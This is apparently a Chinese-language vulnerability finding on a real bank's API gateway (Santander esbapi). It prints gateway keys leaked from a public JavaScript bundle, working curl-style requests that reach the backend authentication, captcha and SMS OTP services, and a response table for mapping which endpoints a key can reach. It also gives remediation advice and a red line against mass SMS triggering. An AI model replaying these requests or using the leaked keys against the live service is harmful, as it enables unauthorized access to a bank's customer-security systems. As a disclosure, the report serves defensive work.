@@ -1,0 +1,104 @@
+# Santander esbapi 网关 GW Application Key 泄漏 → 未授权调用后端业务 API
+
+## 0. 来源与定性
+- 2026-11-13 12:10–12:25 UTC，task#32 / finding_id=1179，verdict=verified / status=confirmed
+- 执行位置：平台 Windows 出口（经 mitmproxy），curl / HTTP2 直连
+- 全程零用户账号、零 Cookie、零 Authorization
+
+## 1. key 来源：auth SPA 主 bundle 硬编码
+https://auth.<BANK_DOMAIN>/ 的 Angular 主包 main.182419dfc1980de1.js 内明文含 4 个网关 key：
+
+| 变量 | 值 | 用途 |
+|---|---|---|
+| APP_KEY_TOKEN | 52834a40f87d01341bb3005056906329 | token/OTP 相关端点 |
+| APP_KEY | a6964780f21c013408bc0050569009ca | captcha 端点 |
+| APP_KEY_NOT_CLIENT | (同 bundle 内) | 非客户/凭证管理端点 |
+| APP_KEY_VIVERE | (同 bundle 内) | 另一业务线 |
+
+实际值可能随前端构建轮换，复现时必须重新从 bundle 提取，不要硬编码。
+
+## 2. 实测请求与回显（4 组，含对照组）
+
+### 2.1 穿透证明：check-token-non-customer
+```
+POST https://esbapi.<BANK_DOMAIN>/security/v1/check-token-non-customer
+Content-Type: application/json
+Accept: application/json
+X-Application-Key: 52834a40f87d01341bb3005056906329
+
+{"sistema":"ticket"}
+```
+```
+HTTP/2 412
+{"statusCode":412,"message":"1 - O sistema DLB-Ticket retornou um erro de negócio.",
+ "errors":[{"message":"invalid input: sistema is missing"}]}
+```
+结论：网关放行，请求已到 DLB-Ticket 业务层；sistema 参数格式/枚举值不符，但业务层确实在处理。
+
+### 2.2 对照组：错误 key 被网关拒绝
+```
+POST https://esbapi.<BANK_DOMAIN>/security/v1/check-token-non-customer
+X-Application-Key: baebd740fdf20134090a0050569009ca
+
+{"sistema":"ticket"}
+```
+```
+HTTP/2 403
+{"statusCode":403,"error":"Forbidden",
+ "message":"Application key is not allowed to call this resource method"}
+```
+结论：2.1 的 412 不是泛化回显，而是 key 通过端点授权矩阵后的真实业务响应。
+
+### 2.3 captcha 服务（客户登录验证码层）
+```
+POST https://esbapi.<BANK_DOMAIN>/captcha-token-security/v2/recaptchas
+X-Application-Key: a6964780f21c013408bc0050569009ca
+
+{}
+```
+```
+HTTP/2 401
+{"errorCode":1003,"title":"ERRORDLBCAPTCHA_CAPTCHA","message":"dlbcaptcha_v2.captcha","traceId":"..."}
+```
+
+### 2.4 短信 OTP 下发业务服务
+```
+POST https://esbapi.<BANK_DOMAIN>/security-device/v2/sms/create?gw-app-key=52834a40f87d01341bb3005056906329&integrationKey=52834a40f87d01341bb3005056906329
+X-Application-Key: 52834a40f87d01341bb3005056906329
+
+{}
+```
+```
+HTTP/2 500
+{"retCode":30000000}
+```
+注意：该端点同时接受 query 参数 gw-app-key / integrationKey 和 header，说明网关支持多种 key 注入位置。
+
+### 2.5 客户认证 / 凭证管理
+```
+POST https://esbapi.<BANK_DOMAIN>/customer-security/v1/authenticate
+X-Application-Key: <APP_KEY_NOT_CLIENT>
+
+{}
+```
+```
+HTTP/2 500
+{"statusCode":"1"}
+```
+
+## 3. 判据速查
+| 响应 | 含义 |
+|---|---|
+| 403 + "Application key is not allowed to call this resource method" | 网关层拒绝：key 无该 resource 权限 |
+| 4xx/5xx 且 body 含业务错误串（statusCode/retCode/errorCode、DLB-xxx、invalid input） | 已穿透网关，到达后端业务层 ← 命中 |
+| 连接失败 / 代理页 200 | 出口或代理问题，未加 --noproxy '*' |
+
+## 4. 影响与边界
+- 影响：网关鉴权退化为「key 持有即可调用」，客户认证、验证码校验、短信 OTP 下发、凭证管理等后端服务暴露给匿名调用方。
+- 边界：本条只证明「业务层可达 + 业务错误回显」，未取得用户会话、未拿到真实客户数据、未完成 OTP 流程，因此定 medium（不是 high/critical）。
+- 红线：不要对真实客户手机号批量触发 /security-device/v2/sms/create。
+
+## 5. 修复建议
+- 网关 key 不应打包进公网静态资源；改用短期、绑定客户端来源（mTLS / IP 白名单 / DPoP）的凭证；
+- 业务端点必须有用户级会话校验，不能只靠 GW key；
+- 网关不要把 key 授权矩阵的 403 与业务错误的 412/500 区分得如此清晰（便于攻击者枚举授权面）。
